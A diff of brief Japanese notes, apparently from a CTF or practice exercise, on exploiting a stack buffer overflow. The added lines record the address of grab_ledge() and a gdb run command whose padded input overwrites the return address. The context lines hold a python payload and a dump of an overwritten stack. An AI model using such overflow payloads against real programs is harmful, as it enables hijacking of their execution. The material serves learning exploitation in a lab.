@@ -14,6 +14,8 @@ main+167にブレイクポイントを設定する。
 ```abcdefghijklmnopqrstuvwxyz0123456789```を標準入力して、何バイトからリターンアドレスを書けばよいか見つける。
 
 
+grab_ledge()の先頭アドレスは0x00000000004011b6
+run <<< $(echo -ne "abcdefghijklmnopqrst\xb6\x11\x40\x00")
 
 $( python -c "print 'A'*24 + '\x67\x07\x40\x00\x00\x00\x00\x00'")
 AAAAAAAAAAAAAAAAAAAAAAAA\x90\xc1\xd0\xb7*\x7f\x00\x00P\xa8\xfa\x96\xfe\x7f\x00\x00\xb7\x11@\x00\x00\x00\x00\x00
